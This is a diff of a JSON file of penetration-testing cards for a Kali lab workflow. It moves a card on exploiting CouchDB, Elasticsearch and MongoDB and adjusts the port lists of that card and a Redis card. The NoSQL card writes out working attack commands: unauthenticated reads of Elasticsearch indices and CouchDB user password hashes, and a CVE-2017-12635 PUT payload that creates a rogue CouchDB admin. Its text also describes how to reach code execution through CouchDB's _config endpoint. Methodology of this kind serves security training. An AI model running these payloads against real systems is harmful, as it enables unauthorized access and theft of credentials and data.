+  "title": "NoSQL exploitation - CouchDB, Elasticsearch and MongoDB (5984, 9200, 27017)",
+  "objective": "Read what these datastores hold without a credential, and check the two that have real remote code execution paths.",
+  "description": "All three are frequently exposed with no authentication. CouchDB and Elasticsearch have well-known code execution routes; MongoDB mostly pays in credentials you then use elsewhere.",
+  "ports": [
+   "2375",
+   "5984",
+   "9200",
+   "27017"
+  ],
+  "commands": [
+   {
+    "cmd": "curl -s http://$IP:9200/_cat/indices?v && curl -s \"http://$IP:9200/_search?pretty&size=20\"",
+    "explanation": "Elasticsearch has no auth by default. List the indices then read documents straight out of them"
+   },
+   {
+    "cmd": "curl -s http://$IP:5984/_all_dbs && curl -s http://$IP:5984/_users/_all_docs?include_docs=true",
+    "explanation": "CouchDB database list and the user documents, which carry password hashes"
+   },
+   {
+    "cmd": "curl -s -X PUT http://$IP:5984/_users/org.couchdb.user:hax -H \"Content-Type: application/json\" -d '{\"type\":\"user\",\"name\":\"hax\",\"roles\":[\"_admin\"],\"roles\":[],\"password\":\"hax\"}'",
+    "explanation": "CVE-2017-12635 - the duplicate roles key makes CouchDB admit an admin. Check the version first"
+   },
+   {
+    "cmd": "searchsploit couchdb elasticsearch mongodb",
+    "explanation": "Version-specific routes, which is how most of these end up being exploited"
+   }
+  ],
+  "expected": "The Elasticsearch calls print an index table and a JSON hit list. CouchDB prints a JSON array of database names and a rows array of user documents. A successful PUT returns a JSON ok true with the new id. searchsploit prints a results table.",
+  "interpretation": "Read before you exploit: all three of these are data stores, and on a lab box the data is usually the point. Elasticsearch indices and CouchDB databases have handed over application credentials, password hashes and personal data that resolve the machine without any exploit at all. CouchDB is the one with a clean code execution path - CVE-2017-12635 creates an admin, and from there the _config endpoint runs a command through an os_daemon or a query server. That only applies to 1.x and 2.x before 2.1.1, so check the version from the root endpoint first. Elasticsearch RCE is real but confined to very old 1.x builds through the Groovy and MVEL script endpoints - searchsploit will tell you quickly whether the version qualifies. MongoDB has no equivalent: treat it as a credential source, dump the databases, and spend the time you saved elsewhere. There is no mongo client installed here, so read it over the HTTP interface or install one deliberately.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "You got code execution, a file read or a credential out of the service. Record it in Evidence."
+   },
+   {
+    "set": "done_none",
+    "when": "Every route here was tried and the service gives nothing. COMPLETE.",
+    "next": "v6-exp-winrm"
+   },
+   {
+    "set": "working",
+    "when": "A route is open and you are still working it. Stay on this until it resolves one way or the other."
+   },
+   {
+    "set": "blocked",
+    "when": "The route exists but you are missing the credential or access it needs. Note what is missing, and come back when you have it."
+   }
+  ],
+  "prereqs": [
+   {
+    "text": "5984, 9200 or 27017 open on this host",
+    "need": "scan"
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v6-svc-nosql",
+    "title": "Elasticsearch / MongoDB / CouchDB enumeration (9200, 27017, 5984)",
+    "why": "what this card consumes - run it first"
+   }
+  ],
+  "install": "No mongosh or mongo client is installed. Elasticsearch and CouchDB are worked over HTTP with curl, which is present.",
+  "priority": 25,
+  "alternatives": [
+   {
+    "cmd": "curl -s 'http://$IP:5984/_all_dbs' && curl -s 'http://$IP:5984/_utils/'",
+    "explanation": "CouchDB Fauxton: the web console is often reachable when the API looks locked down"
+   },
+   {
+    "cmd": "curl -s 'http://$IP:9200/_cluster/health?pretty'",
+    "explanation": "Confirms Elasticsearch is really there before you spend time on the indices"
+   }
+  ]
+ },
+ {
   "id": "v6-exp-proxy",
   "phase": "Standalone: Service Exploitation",
   "kind": "check",
@@ -5946,84 +5969,6 @@
   "priority": 29
  },
  {
-  "id": "v6-exp-nosql",
-  "phase": "Standalone: Service Exploitation",
-  "kind": "check",
-  "env": "kali",
-  "title": "NoSQL exploitation - CouchDB, Elasticsearch and MongoDB (5984, 9200, 27017)",
-  "objective": "Read what these datastores hold without a credential, and check the two that have real remote code execution paths.",
-  "description": "All three are frequently exposed with no authentication. CouchDB and Elasticsearch have well-known code execution routes; MongoDB mostly pays in credentials you then use elsewhere.",
-  "ports": [
-   "5984",
-   "9200",
-   "27017"
-  ],
-  "commands": [
-   {
-    "cmd": "curl -s http://$IP:9200/_cat/indices?v && curl -s \"http://$IP:9200/_search?pretty&size=20\"",
-    "explanation": "Elasticsearch has no auth by default. List the indices then read documents straight out of them"
-   },
-   {
-    "cmd": "curl -s http://$IP:5984/_all_dbs && curl -s http://$IP:5984/_users/_all_docs?include_docs=true",
-    "explanation": "CouchDB database list and the user documents, which carry password hashes"
-   },
-   {
-    "cmd": "curl -s -X PUT http://$IP:5984/_users/org.couchdb.user:hax -H \"Content-Type: application/json\" -d '{\"type\":\"user\",\"name\":\"hax\",\"roles\":[\"_admin\"],\"roles\":[],\"password\":\"hax\"}'",
-    "explanation": "CVE-2017-12635 - the duplicate roles key makes CouchDB admit an admin. Check the version first"
-   },
-   {
-    "cmd": "searchsploit couchdb elasticsearch mongodb",
-    "explanation": "Version-specific routes, which is how most of these end up being exploited"
-   }
-  ],
-  "expected": "The Elasticsearch calls print an index table and a JSON hit list. CouchDB prints a JSON array of database names and a rows array of user documents. A successful PUT returns a JSON ok true with the new id. searchsploit prints a results table.",
-  "interpretation": "Read before you exploit: all three of these are data stores, and on a lab box the data is usually the point. Elasticsearch indices and CouchDB databases have handed over application credentials, password hashes and personal data that resolve the machine without any exploit at all. CouchDB is the one with a clean code execution path - CVE-2017-12635 creates an admin, and from there the _config endpoint runs a command through an os_daemon or a query server. That only applies to 1.x and 2.x before 2.1.1, so check the version from the root endpoint first. Elasticsearch RCE is real but confined to very old 1.x builds through the Groovy and MVEL script endpoints - searchsploit will tell you quickly whether the version qualifies. MongoDB has no equivalent: treat it as a credential source, dump the databases, and spend the time you saved elsewhere. There is no mongo client installed here, so read it over the HTTP interface or install one deliberately.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "You got code execution, a file read or a credential out of the service. Record it in Evidence."
-   },
-   {
-    "set": "done_none",
-    "when": "Every route here was tried and the service gives nothing. COMPLETE.",
-    "next": "v6-exp-winrm"
-   },
-   {
-    "set": "working",
-    "when": "A route is open and you are still working it. Stay on this until it resolves one way or the other."
-   },
-   {
-    "set": "blocked",
-    "when": "The route exists but you are missing the credential or access it needs. Note what is missing, and come back when you have it."
-   }
-  ],
-  "prereqs": [
-   {
-    "text": "5984, 9200 or 27017 open on this host",
-    "need": "scan"
-   }
-  ],
-  "seeAlso": [
-   {
-    "id": "v6-svc-nosql",
-    "title": "Elasticsearch / MongoDB / CouchDB enumeration (9200, 27017, 5984)",
-    "why": "what this card consumes - run it first"
-   }
-  ],
-  "install": "No mongosh or mongo client is installed. Elasticsearch and CouchDB are worked over HTTP with curl, which is present.",
-  "priority": 25,
-  "alternatives": [
-   {
-    "cmd": "curl -s 'http://$IP:5984/_all_dbs' && curl -s 'http://$IP:5984/_utils/'",
-    "explanation": "CouchDB Fauxton: the web console is often reachable when the API looks locked down"
-   },
-   {
-    "cmd": "curl -s 'http://$IP:9200/_cluster/health?pretty'",
-    "explanation": "Confirms Elasticsearch is really there before you spend time on the indices"
-   }
-  ]
- },
- {
   "id": "v6-exp-winrm",
   "phase": "Standalone: Service Exploitation",
   "kind": "check",
@@ -6184,7 +6129,8 @@
   "objective": "Turn an unauthenticated Redis into a file write, and that write into an SSH key or a webshell.",
   "description": "Redis saves its database to a path you control. Set the path to a directory that matters, set a key to your payload, and the save writes your content to disk as the redis user.",
   "ports": [
-   "6379"
+   "6379",
+   "11211"
   ],
   "commands": [
    {
